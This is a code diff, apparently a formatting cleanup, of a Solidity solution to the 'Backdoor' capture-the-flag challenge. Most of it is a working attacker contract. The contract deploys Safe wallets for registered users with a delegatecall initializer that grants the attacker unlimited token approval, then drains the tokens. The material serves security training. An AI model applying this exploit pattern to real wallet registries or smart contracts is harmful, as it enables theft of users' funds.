@@ -71,9 +71,9 @@ contract BackdoorChallenge is Test {
      */
     function test_backdoor() public checkSolvedByPlayer {
         // Exploit code goes here
-        BackdoorAttacker attacker = new BackdoorAttacker(users, walletFactory, walletRegistry, token, singletonCopy, recovery);
+        BackdoorAttacker attacker =
+            new BackdoorAttacker(users, walletFactory, walletRegistry, token, singletonCopy, recovery);
         attacker.attack();
-        
     }
 
     /**
@@ -98,35 +98,36 @@ contract BackdoorChallenge is Test {
     }
 }
 
-
-contract BackdoorAttacker{
-
+contract BackdoorAttacker {
     address[] users;
     SafeProxyFactory factory;
     WalletRegistry registry;
     DamnValuableToken token;
     Safe singletonCopy;
     address recovery;
-    constructor(address[] memory _users, SafeProxyFactory _factory, WalletRegistry _registry, DamnValuableToken _token, Safe _singletonCopy, address _recovery) {
+
+    constructor(
+        address[] memory _users,
+        SafeProxyFactory _factory,
+        WalletRegistry _registry,
+        DamnValuableToken _token,
+        Safe _singletonCopy,
+        address _recovery
+    ) {
         users = _users;
         factory = _factory;
         registry = _registry;
         token = _token;
         singletonCopy = _singletonCopy;
         recovery = _recovery;
-
     }
 
     function attack() external {
-        // set initializer data 
-        bytes memory initialData = abi.encodeWithSelector(
-            this.maliciousApprove.selector,
-            token,
-            address(this)
-        );
+        // set initializer data
+        bytes memory initialData = abi.encodeWithSelector(this.maliciousApprove.selector, token, address(this));
 
         // create wallets for each user
-        for(uint i =0; i< users.length; i++){
+        for (uint256 i = 0; i < users.length; i++) {
             // only one owner and threshold 1
             address[] memory owners = new address[](1);
             owners[0] = users[i];
@@ -139,23 +140,23 @@ contract BackdoorAttacker{
                 initialData,
                 address(0),
                 address(0),
-                uint256(0) );
+                uint256(0)
+            );
             // create proxy with callback to registry
-            factory.createProxyWithCallback(address(singletonCopy), initializer, i, registry); 
+            factory.createProxyWithCallback(address(singletonCopy), initializer, i, registry);
             // transfer tokens from wallet to attacker contract
             address walletAddress = registry.wallets(users[i]);
-            token.transferFrom(walletAddress, address(this), 10 ether);       
-
-    }
+            token.transferFrom(walletAddress, address(this), 10 ether);
+        }
         // transfer all tokens to recovery address
-        token.transfer(recovery, token.balanceOf(address(this)) );
+        token.transfer(recovery, token.balanceOf(address(this)));
     }
-    
-    // address token should be as argument because proxy contract cannot read it same like address(this) == attack contract 
-    function maliciousApprove(DamnValuableToken _token,address _attacker) public {
+
+    // address token should be as argument because proxy contract cannot read it same like address(this) == attack contract
+    function maliciousApprove(DamnValuableToken _token, address _attacker) public {
         // approve the transfer of tokens to the attacker
         // hier cannot write address(this) because the call is delegatecall from safeProxy
-        // if here is address(this) then it is proxy approve to itself 
+        // if here is address(this) then it is proxy approve to itself
         _token.approve(_attacker, type(uint256).max);
     }
 }
